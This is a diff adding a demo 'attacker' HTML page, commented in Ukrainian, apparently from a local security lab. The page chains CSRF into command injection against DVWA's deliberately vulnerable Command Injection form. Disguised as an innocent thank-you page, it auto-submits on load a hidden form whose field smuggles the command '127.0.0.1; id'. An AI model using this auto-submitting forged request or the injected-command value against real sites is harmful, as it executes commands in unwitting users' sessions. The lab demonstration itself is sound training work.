@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<!-- V-06: демо-сторінка «атакувальника» для CSRF→CMDi проти форми DVWA Command Injection (low).
+     Відкривається ЛОКАЛЬНО (file:// або з окремого контейнера). Жертва — залогінений у DVWA користувач.
+     Форма автоматично відправляється на 127.0.0.1:8080 без відома жертви; оскільки форма exec(low)
+     не має анти-CSRF токена, ін'єкція команди виконується в сесії жертви.
+     Команда — нешкідлива (id). Лише локальний стенд. -->
+<html lang="uk"><head><meta charset="utf-8"><title>Безневинна сторінка</title></head>
+<body onload="document.forms[0].submit()">
+  <h1>Дякуємо за візит!</h1>
+  <form action="http://127.0.0.1:8080/vulnerabilities/exec/" method="POST">
+    <input type="hidden" name="ip" value="127.0.0.1; id">
+    <input type="hidden" name="Submit" value="Submit">
+  </form>
+</body></html>
